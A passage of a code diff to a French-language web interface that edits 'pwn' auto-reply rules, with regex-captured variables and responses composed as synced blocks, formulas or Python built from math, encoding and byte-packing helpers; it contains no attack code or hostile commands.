     <div class="pwn-rule${i === pwn.active ? " active" : ""}${r.enabled === false ? " disabled" : ""}" data-i="${i}">
       <div class="pr-head">
         <span class="pr-num">Règle ${i + 1}</span>
         <input class="pr-trigger" value="${escapeHtml(r.trigger)}" placeholder="déclencheur (regex) -- vide = toujours" spellcheck="false" title="la règle ne s'applique que si le texte reçu contient ceci">
         <span class="pr-match muted"></span>
         <label class="inline-check" title="décocher pour ignorer cette règle"><input type="checkbox" class="pr-enabled" ${r.enabled === false ? "" : "checked"}></label>
-        ${pwn.rules.length > 1 ? `<button type="button" class="pr-up btn-link" title="monter (priorité)">↑</button><button type="button" class="pr-del btn-link" title="supprimer la règle">✕</button>` : ""}
+        ${pwn.rules.length > 1 ? `<button type="button" class="pr-up btn-link" title="monter (priorité)" aria-label="monter">${ic("arrow-up")}</button><button type="button" class="pr-del btn-link" title="supprimer la règle" aria-label="supprimer la règle">${ic("x")}</button>` : ""}
       </div>
-      <div class="pwn-vars">${r.vars.length ? r.vars.map((v, j) => `
-        <div class="pwn-var" data-j="${j}">
-          <input class="pv-name" value="${escapeHtml(v.name)}" maxlength="16" spellcheck="false" title="nom de la variable">
-          <input class="pv-regex" value="${escapeHtml(v.regex)}" placeholder="regex avec un groupe ( )" spellcheck="false">
-          <label class="inline-check pv-all" title="toutes les correspondances (liste) au lieu de la dernière"><input type="checkbox" class="pv-allbox" ${v.all ? "checked" : ""}>toutes</label>
+      <div class="pr-sec-t">Variables <span class="muted">— sélectionne un nombre ou un mot dans le terminal pour en ajouter une</span></div>
+      <div class="pwn-vars">${r.vars.length ? r.vars.map((v, j) => {
+        const showRx = v.showRx || !v.regex;
+        return `
+        <div class="pwn-var" data-j="${j}" style="--rc:${pwnVarColor(j)}">
+          <input class="pv-name" value="${escapeHtml(v.name)}" maxlength="16" spellcheck="false" title="nom de la variable — même couleur que son surlignage dans le terminal (Tester les regex)" aria-label="nom de la variable">
+          <span class="pv-eq">=</span>
           <span class="pv-val muted">…</span>
-          <button type="button" class="pv-del btn-link" title="supprimer">✕</button>
-        </div>`).join("") : `<div class="muted pwn-vars-empty">Aucune variable : sélectionne un nombre ou un mot dans le terminal.</div>`}
+          <select class="pv-which" title="si la question contient plusieurs fois ce motif">
+            <option value="last"${v.all ? "" : " selected"}>la dernière trouvée</option>
+            <option value="all"${v.all ? " selected" : ""}>toutes (liste)</option>
+          </select>
+          <select class="pv-format" title="transformer la valeur capturée">${PWN_FORMATS.map(([val, lab]) => `<option value="${val}"${(v.format || "") === val ? " selected" : ""}>${escapeHtml(lab)}</option>`).join("")}</select>
+          <button type="button" class="pv-rxbtn btn-link${showRx ? " on" : ""}" title="voir ou modifier la regex (générée toute seule)" aria-expanded="${showRx}">regex</button>
+          <button type="button" class="pv-del btn-link" title="supprimer la variable" aria-label="supprimer">${ic("x")}</button>
+          ${showRx ? `<input class="pv-regex" value="${escapeHtml(v.regex)}" placeholder="regex avec un groupe ( ), ex : font (\\d+)" spellcheck="false" aria-label="regex de ${escapeHtml(v.name)}">` : ""}
+        </div>`; }).join("") : `<div class="muted pwn-vars-empty">Aucune variable : sélectionne un nombre ou un mot dans le terminal.</div>`}
       </div>
-      <button type="button" class="pr-addvar btn-link">+ variable avec une regex écrite à la main</button>
+      <div class="pr-var-actions">
+        <button type="button" class="pr-regtest" title="Ouvre une nouvelle connexion, récupère ce que le serveur envoie et surligne dans le terminal ce que capturent les variables de cette règle">${ic("crosshair")}Tester les variables</button>
+        <button type="button" class="pr-addvar btn-link">+ variable écrite à la main</button>
+      </div>
+      <div class="pr-sec-t">Réponse</div>
       <div class="pr-mode">
-        <button type="button" class="pr-mode-btn${r.mode !== "script" ? " on" : ""}" data-mode="formula">Formule</button>
-        <button type="button" class="pr-mode-btn${r.mode === "script" ? " on" : ""}" data-mode="script">Script Python</button>
+        <div class="pr-build" role="tablist">
+          <button type="button" class="pr-view-btn${view === "blocks" ? " on" : ""}" data-view="blocks">Blocs</button>
+          <button type="button" class="pr-view-btn${view === "text" ? " on" : ""}" data-view="text">Formule</button>
+          <button type="button" class="pr-view-btn${view === "python" ? " on" : ""}" data-view="python">Python</button>
+        </div>
+        <span class="pr-sync muted" title="les trois vues montrent la même réponse">${custom ? "" : "blocs, formule et Python synchronisés"}</span>
         <label class="inline-check" style="margin-left:auto" title="ajouter un retour à la ligne après la réponse"><input type="checkbox" class="pr-newline" ${r.newline === false ? "" : "checked"}> + \\n</label>
       </div>
-      ${r.mode === "script"
-        ? `<textarea class="pr-script" rows="9" spellcheck="false">${escapeHtml(r.script || PWN_SCRIPT_TEMPLATE)}</textarea>`
-        : `<input class="pr-formula" value="${escapeHtml(r.formula)}" placeholder="ex : a*b   op(a,o,b)   calc(e)   rev(w)   hex(a)" autocomplete="off" spellcheck="false">`}
+      ${custom && view !== "python" ? `<div class="pr-custom">Ton script Python contient du code que les blocs ne savent pas afficher : il n'est pas utilisé dans cette vue. <button type="button" class="btn-link pr-overwrite">remplacer le script par cette réponse</button></div>` : ""}
+      ${view === "python"
+        ? `<textarea class="pr-script" rows="${Math.max(5, (r.script || "").split("\n").length + 1)}" spellcheck="false">${escapeHtml(r.script || "")}</textarea>
+           <div class="pr-script-state${custom ? " custom" : ""}">${custom ? "Code Python libre : les blocs ne peuvent pas l'afficher. Ils reprendront dès que le script reviendra à la forme « return … »." : "Les blocs et la formule suivent ce script en direct."}</div>`
+        : view === "blocks"
+          ? `<div class="pr-blocks-editor"></div>`
+          : `${r.vars.some(v => v.name) ? `<div class="pr-blocks"><span class="muted">Insérer :</span>${r.vars.filter(v => v.name).map(v => `<button type="button" class="pwn-block" data-block="${escapeHtml(v.name)}">${escapeHtml(v.name)}</button>`).join("")}</div>` : ""}<input class="pr-formula" value="${escapeHtml(r.formula)}" placeholder="ex : a*b   op(a,o,b)   calc(e)   rev(w)   hex(a)" autocomplete="off" spellcheck="false"><div class="pr-formula-state muted"></div>`}
       <div class="pr-chips-slot"></div>
-    </div>`).join("");
+    </div>`; }).join("");
   box.querySelectorAll(".pwn-rule").forEach(card => {
     const i = parseInt(card.dataset.i, 10);
     const r = pwn.rules[i];
@@ -2720,22 +3387,71 @@ function renderPwnRules() {
     on(".pr-enabled", "change", (e) => { r.enabled = e.target.checked; card.classList.toggle("disabled", !r.enabled); pwnSave(); schedulePwnPreview(); });
     on(".pr-del", "click", () => { pwn.rules.splice(i, 1); pwn.active = Math.max(0, pwn.active - (pwn.active >= i ? 1 : 0)); renderPwnRules(); pwnSave(); schedulePwnPreview(); });
     on(".pr-up", "click", () => { if (i > 0) { [pwn.rules[i - 1], pwn.rules[i]] = [pwn.rules[i], pwn.rules[i - 1]]; pwn.active = i - 1; renderPwnRules(); pwnSave(); schedulePwnPreview(); } });
-    on(".pr-addvar", "click", () => { r.vars.push({ name: nextVarName(r), regex: "", all: false }); renderPwnRules(); pwnSave(); $$(`.pwn-rule[data-i="${i}"] .pv-regex`).pop()?.focus(); });
-    on(".pr-mode-btn", "click", (e) => { r.mode = e.currentTarget.dataset.mode; renderPwnRules(); pwnSave(); schedulePwnPreview(); });
+    on(".pr-addvar", "click", () => { r.vars.push({ name: nextVarName(r), regex: "", all: false, showRx: true }); blkSyncFromTree(r); renderPwnRules(); pwnSave(); $$(`.pwn-rule[data-i="${i}"] .pv-regex`).pop()?.focus(); });
+    on(".pr-regtest", "click", (e) => { setActiveRule(i); pwnRegTest(e.currentTarget, i); });
+    on(".pr-view-btn", "click", (e) => {
+      const v = e.currentTarget.dataset.view;
+      r.mode = v === "python" ? "script" : "formula";
+      if (v !== "python") r.useBlocks = v === "blocks";
+      renderPwnRules(); pwnSave(); schedulePwnPreview();
+    });
+    on(".pr-overwrite", "click", () => { r.scriptCustom = false; blkSyncFromTree(r); renderPwnRules(); pwnSave(); schedulePwnPreview(); });
     on(".pr-newline", "change", (e) => { r.newline = e.target.checked; pwnSave(); schedulePwnPreview(); });
-    on(".pr-formula", "input", (e) => { r.formula = e.target.value; pwnSave(); schedulePwnPreview(); });
+    // Formule tapée : les blocs (et le script) suivent quand elle est lisible.
+    const formulaState = card.querySelector(".pr-formula-state");
+    const onFormula = (val) => {
+      r.formula = val;
+      const p = blkParse(val, "formula");
+      if (p.ok) { r.blockTree = p.node; if (!r.scriptCustom) r.script = blkGenScript(r); }
+      if (formulaState) formulaState.textContent = p.ok ? "" : "les blocs ne suivent pas cette formule (syntaxe non reconnue)";
+      pwnSave(); schedulePwnPreview();
+    };
+    on(".pr-formula", "input", (e) => onFormula(e.target.value));
     on(".pr-formula", "keydown", (e) => { if (e.key === "Enter") { e.preventDefault(); $("#btn-pwn-send-result").click(); } });
-    on(".pr-script", "input", (e) => { r.script = e.target.value; pwnSave(); schedulePwnPreview(); });
+    on(".pwn-block", "mousedown", (e) => e.preventDefault());  // garde le focus dans la formule
+    on(".pwn-block", "click", (e) => {
+      const name = e.currentTarget.dataset.block;
+      const f = card.querySelector(".pr-formula");
+      if (!f) return;
+      const st = f.selectionStart ?? f.value.length, en = f.selectionEnd ?? f.value.length;
+      f.value = f.value.slice(0, st) + name + f.value.slice(en);
+      const pos = st + name.length;
+      f.focus(); f.setSelectionRange(pos, pos);
+      onFormula(f.value);
+    });
+    // Script tapé : s'il garde la forme « return … », blocs et formule suivent.
+    on(".pr-script", "input", (e) => {
+      r.script = e.target.value;
+      const p = blkParseScript(r.script);
+      const wasCustom = r.scriptCustom;
+      r.scriptCustom = !p.ok;
+      if (p.ok) { r.blockTree = p.node; const c = compileBlock(r.blockTree); if (c.ok) r.formula = c.s; }
+      if (wasCustom !== r.scriptCustom) {
+        const st = card.querySelector(".pr-script-state");
+        st.classList.toggle("custom", r.scriptCustom);
+        st.textContent = r.scriptCustom ? "Code Python libre : les blocs ne peuvent pas l'afficher. Ils reprendront dès que le script reviendra à la forme « return … »." : "Les blocs et la formule suivent ce script en direct.";
+        card.querySelector(".pr-sync").textContent = r.scriptCustom ? "" : "blocs, formule et Python synchronisés";
+      }
+      pwnSave(); schedulePwnPreview();
+    });
     on(".pr-script", "keydown", (e) => {      // Tab = 4 espaces dans le script
-      if (e.key === "Tab") { e.preventDefault(); const t = e.target, p = t.selectionStart; t.setRangeText("    ", p, t.selectionEnd, "end"); r.script = t.value; pwnSave(); }
+      if (e.key === "Tab") { e.preventDefault(); const t = e.target, p = t.selectionStart; t.setRangeText("    ", p, t.selectionEnd, "end"); t.dispatchEvent(new Event("input")); }
     });
     card.querySelectorAll(".pwn-var").forEach(row => {
       const j = parseInt(row.dataset.j, 10);
-      row.querySelector(".pv-name").addEventListener("input", (e) => { r.vars[j].name = e.target.value.trim(); pwnSave(); schedulePwnPreview(); });
-      row.querySelector(".pv-regex").addEventListener("input", (e) => { r.vars[j].regex = e.target.value; pwnSave(); schedulePwnPreview(); });
-      row.querySelector(".pv-allbox").addEventListener("change", (e) => { r.vars[j].all = e.target.checked; pwnSave(); schedulePwnPreview(); });
-      row.querySelector(".pv-del").addEventListener("click", () => { r.vars.splice(j, 1); renderPwnRules(); pwnSave(); schedulePwnPreview(); });
+      row.querySelector(".pv-name").addEventListener("input", (e) => { r.vars[j].name = e.target.value.trim(); blkSyncFromTree(r); pwnSave(); schedulePwnPreview(); });
+      row.querySelector(".pv-name").addEventListener("change", () => renderPwnRules());   // palette des blocs à jour
+      row.querySelector(".pv-regex")?.addEventListener("input", (e) => { r.vars[j].regex = e.target.value; pwnSave(); schedulePwnPreview(); });
+      row.querySelector(".pv-which").addEventListener("change", (e) => { r.vars[j].all = e.target.value === "all"; pwnSave(); schedulePwnPreview(); });
+      row.querySelector(".pv-format").addEventListener("change", (e) => { r.vars[j].format = e.target.value; pwnSave(); schedulePwnPreview(); });
+      row.querySelector(".pv-rxbtn").addEventListener("click", () => {
+        const v = r.vars[j]; v.showRx = !(v.showRx || !v.regex);
+        renderPwnRules(); pwnSave();
+        if (v.showRx) $(`.pwn-rule[data-i="${i}"] .pwn-var[data-j="${j}"] .pv-regex`)?.focus();
+      });
+      row.querySelector(".pv-del").addEventListener("click", () => { r.vars.splice(j, 1); blkSyncFromTree(r); renderPwnRules(); pwnSave(); schedulePwnPreview(); });
     });
+    if (pwnView(r) === "blocks") renderBlockEditor(card, r);
   });
   placePwnChips();
   updatePwnRuleValues();
@@ -2747,6 +3463,26 @@ function setActiveRule(i) {
   placePwnChips();
   pwnSave();
 }
+// Miroir JS des remises en forme de prog_rules.py, pour l'aperçu de la valeur.
+function applyPwnFormat(val, fmt) {
+  if (!fmt || val == null) return val;
+  try {
+    switch (fmt) {
+      case "base64": return btoa(unescape(encodeURIComponent(val)));
+      case "base64_decode": return decodeURIComponent(escape(atob(val)));
+      case "hex": return Array.from(new TextEncoder().encode(val)).map(b => b.toString(16).padStart(2, "0")).join("");
+      case "unhex": return (val.replace(/\s/g, "").match(/../g) || []).map(h => String.fromCharCode(parseInt(h, 16))).join("") || val;
+      case "reverse": return val.split("").reverse().join("");
+      case "upper": return val.toUpperCase();
+      case "lower": return val.toLowerCase();
+      case "strip": return val.trim();
+      case "int": { const m = String(val).match(/-?\d+/); return m ? m[0] : val; }
+      case "urlenc": return encodeURIComponent(val);
+      case "urldec": return decodeURIComponent(val);
+      default: return val;
+    }
+  } catch { return val; }
+}
 function updatePwnRuleValues() {
   const text = pwnSource();
   $$("#pwn-rules .pwn-rule").forEach(card => {
@@ -2757,19 +3493,573 @@ function updatePwnRuleValues() {
     else {
       let ok = false, bad = false;
       try { ok = new RegExp(r.trigger).test(text); } catch { bad = true; }
-      m.textContent = bad ? "regex ?" : ok ? "✓" : "✗";
+      m.innerHTML = bad ? "regex ?" : ic(ok ? "check" : "x");
       m.className = "pr-match " + (bad || !ok ? "bad" : "good");
       m.title = bad ? "regex invalide" : ok ? "correspond à la dernière question" : "ne correspond pas à la dernière question";
     }
     card.querySelectorAll(".pwn-var").forEach(row => {
       const v = r.vars[parseInt(row.dataset.j, 10)];
       const el = row.querySelector(".pv-val");
+      if (!text.trim()) { el.className = "pv-val muted"; el.textContent = "connecte-toi pour voir sa valeur"; el.title = ""; return; }
       const res = jsMatches(v.regex, text, v.all);
-      el.classList.toggle("bad", !!(res.error || res.none));
-      el.textContent = res.error ? res.error : res.none ? "pas trouvé" : res.value.length > 40 ? res.value.slice(0, 40) + "…" : res.value;
-      el.title = res.value || "";
+      el.className = "pv-val" + (res.error || res.none ? " bad" : "");
+      const shown = res.error === "regex vide" ? "pas encore de regex : clique « regex »"
+        : res.error ? "regex invalide : clique « regex » pour la corriger"
+        : res.none ? "introuvable dans la dernière question" : applyPwnFormat(res.value, v.format);
+      el.textContent = (!res.error && !res.none && shown.length > 90) ? shown.slice(0, 90) + "…" : shown;
+      el.title = shown || "";
     });
   });
+}
+
+// ══ Blocs façon Scratch : on compose la formule en emboîtant des blocs ══
+// Opérateurs binaires : [symbole Python, libellé, catégorie de la palette].
+// (« ^ » n'est pas proposé : le moteur le lit comme une puissance ; ou exclusif = bloc xor.)
+const BLK_OPS = [
+  ["+", "+", "calc"], ["-", "−", "calc"], ["*", "×", "calc"], ["/", "÷", "calc"], ["//", "÷ entier", "calc"],
+  ["%", "modulo", "calc"], ["**", "puissance", "calc"],
+  ["==", "égal", "logic"], ["!=", "différent", "logic"], ["<", "<", "logic"], [">", ">", "logic"],
+  ["<=", "≤", "logic"], [">=", "≥", "logic"], ["and", "et", "logic"], ["or", "ou", "logic"],
+  ["&", "et (bits)", "logic"], ["|", "ou (bits)", "logic"], ["<<", "décalage ←", "logic"], [">>", "décalage →", "logic"],
+];
+// Catégories de la palette (onglets façon Scratch).
+const BLK_CATS = [
+  ["base", "Variables"], ["calc", "Calcul"], ["nums", "Nombres"], ["bases", "Bases"],
+  ["text", "Texte & listes"], ["enc", "Encodage & crypto"], ["bytes", "Octets"], ["logic", "Logique"],
+];
+// Fonctions du moteur (calc.py / calc_helpers.py) : [nom, trous, libellé, catégorie].
+// Un trou suffixé « ? » est facultatif : laissé vide, il n'est pas envoyé.
+const BLK_FUNCS = [
+  ["calc", ["texte"], "calculer le texte", "calc"], ["op", ["a", "opérateur", "b"], "opérateur lu", "calc"],
+  ["abs", ["x"], "valeur absolue", "calc"], ["round", ["x", "décimales?"], "arrondi", "calc"],
+  ["floor", ["x"], "partie entière ↓", "calc"], ["ceil", ["x"], "partie entière ↑", "calc"],
+  ["sqrt", ["x"], "racine carrée", "calc"], ["isqrt", ["x"], "racine entière", "calc"], ["cbrt", ["x"], "racine cubique", "calc"],
+  ["iroot", ["x", "k"], "racine k-ième", "calc"], ["pow", ["x", "y", "modulo?"], "puissance (mod)", "calc"],
+  ["invmod", ["a", "m"], "inverse modulaire", "calc"], ["gcd", ["a", "b"], "pgcd", "calc"], ["lcm", ["a", "b"], "ppcm", "calc"],
+  ["min", ["a", "b"], "min", "calc"], ["max", ["a", "b"], "max", "calc"], ["sum", ["liste"], "somme", "calc"],
+  ["prod", ["liste"], "produit", "calc"], ["mean", ["liste"], "moyenne", "calc"], ["median", ["liste"], "médiane", "calc"],
+  ["factorial", ["n"], "factorielle", "calc"], ["comb", ["n", "k"], "combinaisons", "calc"], ["perm", ["n", "k"], "arrangements", "calc"],
+  ["divmod", ["a", "b"], "quotient, reste", "calc"], ["log", ["x", "base?"], "log", "calc"], ["log2", ["x"], "log2", "calc"],
+  ["log10", ["x"], "log10", "calc"], ["exp", ["x"], "exp", "calc"],
+
+  ["isprime", ["n"], "est premier ?", "nums"], ["nextprime", ["n"], "premier suivant", "nums"], ["prevprime", ["n"], "premier précédent", "nums"],
+  ["factor", ["n"], "facteurs premiers", "nums"], ["phi", ["n"], "indicatrice d'Euler", "nums"], ["divisors", ["n"], "diviseurs", "nums"],
+  ["fib", ["n"], "fibonacci", "nums"], ["digits", ["n"], "somme des chiffres", "nums"], ["crt", ["restes", "modules"], "restes chinois", "nums"],
+  ["words2num", ["texte"], "mots → nombre", "nums"], ["num2words", ["n"], "nombre → mots", "nums"],
+  ["roman", ["n"], "nombre → romain", "nums"], ["unroman", ["texte"], "romain → nombre", "nums"],
+
+  ["hex", ["n"], "en hexa", "bases"], ["bin", ["n"], "en binaire", "bases"], ["oct", ["n"], "en octal", "bases"],
+  ["tobase", ["n", "base"], "vers base", "bases"], ["frombase", ["texte", "base"], "depuis base", "bases"],
+  ["fromhex", ["texte"], "hexa → nombre", "bases"], ["frombin", ["texte"], "binaire → nombre", "bases"],
+  ["int", ["x", "base?"], "en nombre", "bases"], ["zfill", ["texte", "longueur"], "compléter de 0", "bases"],
+  ["chr", ["code"], "code → caractère", "bases"], ["ord", ["caractère"], "caractère → code", "bases"],
+  ["tobin8", ["texte"], "texte → binaire 8 bits", "bases"], ["frombin8", ["bits"], "binaire 8 bits → texte", "bases"],
+  ["texthex", ["texte"], "texte → hexa", "bases"], ["unhextext", ["hexa"], "hexa → texte", "bases"],
+
+  ["nums", ["texte"], "les nombres", "text"], ["floats", ["texte"], "les décimaux", "text"], ["words", ["texte"], "les mots", "text"],
+  ["__idx", ["liste", "position"], "élément n°", "text"], ["len", ["x"], "longueur", "text"],
+  ["rev", ["texte"], "inverser", "text"], ["upper", ["texte"], "MAJUSCULES", "text"], ["lower", ["texte"], "minuscules", "text"],
+  ["title", ["texte"], "Capitales", "text"], ["strip", ["texte"], "sans espaces autour", "text"],
+  ["replace", ["texte", "chercher", "remplacer"], "remplacer", "text"], ["split", ["texte", "séparateur?"], "découper", "text"],
+  ["join", ["liste", "séparateur?"], "joindre", "text"], ["count", ["texte", "motif"], "compter", "text"],
+  ["sorted", ["liste", "décroissant?"], "trier", "text"], ["reversed", ["liste"], "liste inversée", "text"],
+  ["unique", ["liste"], "sans doublons", "text"], ["mode", ["liste"], "le plus fréquent", "text"],
+  ["str", ["x"], "en texte", "text"], ["num", ["texte"], "texte → nombre", "text"],
+
+  ["b64", ["texte"], "base64", "enc"], ["unb64", ["texte"], "dé-base64", "enc"], ["b32", ["texte"], "base32", "enc"],
+  ["unb32", ["texte"], "dé-base32", "enc"], ["b85", ["texte"], "base85", "enc"], ["unb85", ["texte"], "dé-base85", "enc"],
+  ["urlenc", ["texte"], "URL encode", "enc"], ["urldec", ["texte"], "URL decode", "enc"],
+  ["morse", ["texte"], "texte → morse", "enc"], ["unmorse", ["morse"], "morse → texte", "enc"],
+  ["rot13", ["texte"], "rot13", "enc"], ["rot47", ["texte"], "rot47", "enc"], ["caesar", ["texte", "décalage"], "césar", "enc"],
+  ["atbash", ["texte"], "atbash", "enc"], ["vigenere", ["texte", "clé", "déchiffrer?"], "vigenère", "enc"],
+  ["xorstr", ["texte", "clé"], "xor texte", "enc"],
+  ["md5", ["texte"], "md5", "enc"], ["sha1", ["texte"], "sha1", "enc"], ["sha256", ["texte"], "sha256", "enc"],
+  ["sha512", ["texte"], "sha512", "enc"], ["crc32", ["texte"], "crc32", "enc"],
+
+  ["p8", ["x", "endian?"], "p8", "bytes"], ["p16", ["x", "endian?"], "p16", "bytes"], ["p32", ["x", "endian?"], "p32", "bytes"],
+  ["p64", ["x", "endian?"], "p64", "bytes"], ["u32", ["octets", "endian?"], "u32", "bytes"], ["u64", ["octets", "endian?"], "u64", "bytes"],
+  ["unhex", ["hexa"], "hexa → octets", "bytes"], ["enhex", ["octets"], "octets → hexa", "bytes"],
+  ["tobytes", ["texte"], "texte → octets", "bytes"], ["text", ["octets"], "octets → texte", "bytes"],
+  ["cyclic", ["n"], "motif cyclique", "bytes"], ["cyclic_find", ["x"], "position dans le motif", "bytes"],
+
+  ["xor", ["a", "b"], "ou exclusif (xor)", "logic"], ["__if", ["condition", "alors", "sinon"], "si … alors … sinon", "logic"],
+];
+const BLK_FUNC_BY = Object.fromEntries(BLK_FUNCS.map(f => [f[0], f]));
+const BLK_OP_SYMS = new Set(BLK_OPS.map(o => o[0]));
+
+// Arbre de blocs -> chaîne de formule (celle que le moteur Python évalue).
+function compileBlock(node) {
+  if (!node) return { ok: false };
+  if (node.t === "var") return node.name ? { ok: true, s: node.name } : { ok: false };
+  if (node.t === "num") { const v = String(node.val ?? "").trim(); return (v !== "" && !isNaN(Number(v))) ? { ok: true, s: v } : { ok: false }; }
+  if (node.t === "str") return { ok: true, s: JSON.stringify(node.val ?? "") };
+  if (node.t === "op") {
+    if (!BLK_OP_SYMS.has(node.op)) return { ok: false };
+    const a = compileBlock(node.a), b = compileBlock(node.b);
+    return (a.ok && b.ok) ? { ok: true, s: `(${a.s} ${node.op} ${b.s})` } : { ok: false };
+  }
+  if (node.t === "fn") {
+    const def = BLK_FUNC_BY[node.fn];
+    const labels = def ? def[1] : [];
+    const args = (node.args || []).slice();
+    // trous facultatifs vides en fin de liste : on ne les envoie pas
+    while (args.length && !args[args.length - 1] && String(labels[args.length - 1] || "").endsWith("?")) args.pop();
+    const p = args.map(compileBlock);
+    if (!p.every(x => x.ok)) return { ok: false };
+    const s = p.map(x => x.s);
+    if (node.fn === "__idx") return s.length === 2 ? { ok: true, s: `${s[0]}[${s[1]}]` } : { ok: false };
+    if (node.fn === "__if") return s.length === 3 ? { ok: true, s: `(${s[1]} if ${s[0]} else ${s[2]})` } : { ok: false };
+    if (!/^[A-Za-z_]\w*$/.test(node.fn || "")) return { ok: false };
+    return { ok: true, s: `${node.fn}(${s.join(", ")})` };
+  }
+  return { ok: false };
+}
+// ══ Blocs ↔ formule texte ↔ script Python : une seule réponse, trois vues ══
+// Fonctions du moteur que Python masque par un builtin au sens différent :
+// le script généré passe par fx.<nom> (fourni par prog_worker) pour donner
+// exactement le même résultat que la formule.
+const BLK_PY_FX = new Set(["bin", "bytes", "chr", "hex", "len", "oct", "ord", "range", "reversed", "sorted", "sum"]);
+
+// Lit une expression (syntaxe formule ou Python) et la traduit en arbre de blocs.
+// Renvoie { ok, node } ; node = null pour « rien » (None / vide).
+function blkParse(src, mode = "formula") {
+  const toks = [];
+  const re = /\s*(?:(0x[0-9a-fA-F]+|0b[01]+|\d+\.?\d*(?:[eE][+-]?\d+)?|\.\d+(?:[eE][+-]?\d+)?)|("(?:[^"\\]|\\.)*"|'(?:[^'\\]|\\.)*')|([A-Za-z_]\w*)|(\*\*|\/\/|<<|>>|<=|>=|==|!=|[-+*\/%<>&|^~()[\],.]))/y;
+  let pos = 0;
+  src = String(src ?? "");
+  while (pos < src.length) {
+    if (/^\s*$/.test(src.slice(pos))) break;
+    re.lastIndex = pos;
+    const m = re.exec(src);
+    if (!m) return { ok: false };
+    pos = re.lastIndex;
+    if (m[1] !== undefined) toks.push({ k: "num", v: m[1] });
+    else if (m[2] !== undefined) toks.push({ k: "str", v: m[2] });
+    else if (m[3] !== undefined) toks.push({ k: ["and", "or", "not", "if", "else", "lambda", "for", "in", "is"].includes(m[3]) ? "op" : "name", v: m[3] });
+    else toks.push({ k: "op", v: mode === "formula" && m[4] === "^" ? "**" : m[4] });
+  }
+  let i = 0;
+  const peek = (v) => toks[i] && toks[i].k === "op" && toks[i].v === v;
+  const eat = (v) => { if (peek(v)) { i++; return true; } return false; };
+  const fail = () => { throw new Error("syntaxe"); };
+  const unq = (s) => {
+    const body = s.slice(1, -1);
+    return body.replace(/\\(x[0-9a-fA-F]{2}|u[0-9a-fA-F]{4}|.)/g, (_, c) => {
+      if (c[0] === "x" || c[0] === "u") return String.fromCharCode(parseInt(c.slice(1), 16));
+      return { n: "\n", t: "\t", r: "\r", "0": "\0" }[c] ?? c;
+    });
+  };
+  const bin = (op, a, b) => (op === "^" ? { t: "fn", fn: "xor", args: [a, b] } : { t: "op", op, a, b });
+  const call = (name, args) => {
+    if (name === "div" || name === "mul") return args.length === 2 ? { t: "op", op: name === "div" ? "/" : "*", a: args[0], b: args[1] } : fail();
+    const d = BLK_FUNC_BY[name];
+    if (!d || name.startsWith("__")) return { t: "fn", fn: name, free: true, args };
+    if (args.length > d[1].length) return fail();
+    return { t: "fn", fn: name, args: d[1].map((_, k) => (k < args.length ? args[k] : null)) };
+  };
+  const NONE = { t: "none" };
+  const atom = () => {
+    const t = toks[i++]; if (!t) fail();
+    if (t.k === "num") return { t: "num", val: t.v };
+    if (t.k === "str") return { t: "str", val: unq(t.v) };
+    if (t.k === "name") {
+      if (t.v === "None") return NONE;
+      if (t.v === "fx" && eat(".")) {
+        const n = toks[i++]; if (!n || n.k !== "name" || !peek("(")) fail();
+        return { fxName: n.v };
+      }
+      return peek("(") ? { fxName: t.v } : { t: "var", name: t.v };
+    }
+    if (t.k === "op" && t.v === "(") { const e = expr(); if (!eat(")")) fail(); return e; }
+    return fail();
+  };
+  const postfix = () => {
+    let n = atom();
+    for (;;) {
+      if (n.fxName !== undefined) {
+        if (!eat("(")) fail();
+        const args = [];
+        if (!eat(")")) { do { args.push(expr()); } while (eat(",")); if (!eat(")")) fail(); }
+        n = call(n.fxName, args.map(a => (a === NONE ? null : a)));
+      } else if (eat("[")) {
+        const idx = expr(); if (!eat("]")) fail();
+        n = { t: "fn", fn: "__idx", args: [n === NONE ? null : n, idx === NONE ? null : idx] };
+      } else return n;
+    }
+  };
+  const power = () => { const b = postfix(); return eat("**") ? bin("**", b, unary()) : b; };
+  const unary = () => {
+    if (eat("-")) { const x = unary(); return x.t === "num" ? { t: "num", val: x.val.startsWith("-") ? x.val.slice(1) : "-" + x.val } : { t: "op", op: "-", a: { t: "num", val: "0" }, b: x }; }
+    if (eat("+")) return unary();
+    if (peek("~") || peek("not")) fail();
+    return power();
+  };
+  const level = (next, ops) => () => {
+    let a = next();
+    for (;;) { const op = ops.find(o => peek(o)); if (!op) return a; i++; a = bin(op, a, next()); }
+  };
+  const term = level(unary, ["//", "*", "/", "%"]);
+  const arith = level(term, ["+", "-"]);
+  const shift = level(arith, ["<<", ">>"]);
+  const band = level(shift, ["&"]);
+  const bxor = level(band, ["^"]);
+  const bor = level(bxor, ["|"]);
+  const cmp = () => { const a = bor(); const op = ["==", "!=", "<=", ">=", "<", ">"].find(o => peek(o)); if (!op) return a; i++; return bin(op, a, bor()); };
+  const and_ = level(cmp, ["and"]);
+  const or_ = level(and_, ["or"]);
+  const expr = () => {
+    const a = or_();
+    if (eat("if")) { const c = or_(); if (!eat("else")) fail(); const b = expr(); return { t: "fn", fn: "__if", args: [c, a, b] }; }
+    return a;
+  };
+  try {
+    if (!toks.length) return { ok: true, node: null };
+    const n = expr();
+    if (i !== toks.length) return { ok: false };
+    // NONE -> trou vide (un « None » écrit dans un trou du script généré)
+    const clean = (x) => {
+      if (!x || x === NONE) return null;
+      if (x.t === "op") { x.a = clean(x.a); x.b = clean(x.b); }
+      if (x.t === "fn") x.args = x.args.map(clean);
+      return x;
+    };
+    return { ok: true, node: clean(n) };
+  } catch { return { ok: false }; }
+}
+
+// Arbre -> expression Python (les trous vides deviennent None).
+function blkToPy(node) {
+  if (!node) return "None";
+  if (node.t === "var") return node.name || "None";
+  if (node.t === "num") { const v = String(node.val ?? "").trim(); return v !== "" && !isNaN(Number(v)) ? v : "None"; }
+  if (node.t === "str") return JSON.stringify(node.val ?? "");
+  if (node.t === "op") {
+    const a = blkToPy(node.a), b = blkToPy(node.b);
+    if (node.op === "/") return `fx.div(${a}, ${b})`;
+    return `(${a} ${node.op} ${b})`;
+  }
+  if (node.t === "fn") {
+    const def = BLK_FUNC_BY[node.fn];
+    const labels = def ? def[1] : [];
+    const args = (node.args || []).slice();
+    while (args.length && !args[args.length - 1] && String(labels[args.length - 1] || "").endsWith("?")) args.pop();
+    const s = args.map(blkToPy);
+    if (node.fn === "__idx") return `${s[0] ?? "None"}[${s[1] ?? "None"}]`;
+    if (node.fn === "__if") return `(${s[1] ?? "None"} if ${s[0] ?? "None"} else ${s[2] ?? "None"})`;
+    if (node.fn === "xor") return `(${s[0] ?? "None"} ^ ${s[1] ?? "None"})`;
+    const name = node.fn || "fonction";
